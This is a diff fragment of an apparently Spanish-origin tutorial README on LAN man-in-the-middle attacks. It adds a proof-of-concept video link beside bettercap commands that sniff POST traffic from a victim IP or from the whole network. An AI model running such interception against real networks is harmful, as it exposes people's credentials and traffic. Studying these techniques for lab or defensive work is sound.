@@ -71,6 +71,9 @@ We should see all devices connected to our network, IP 192.168.100.251.
 ```console
 bettercap -T [IP VÍCTIMA] --proxy -P POST
 ```
+
+![Video mitmAp photos](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/mitmap%20poc.mp4)
+
 In my case it would be as follows: `bettercap -T 192.168.100.251 -proxy -P POST`
 
 If we want the attack to be made to the entire network, we simply do not specify the IP of the victim, and it will start to capture all the network traffic.
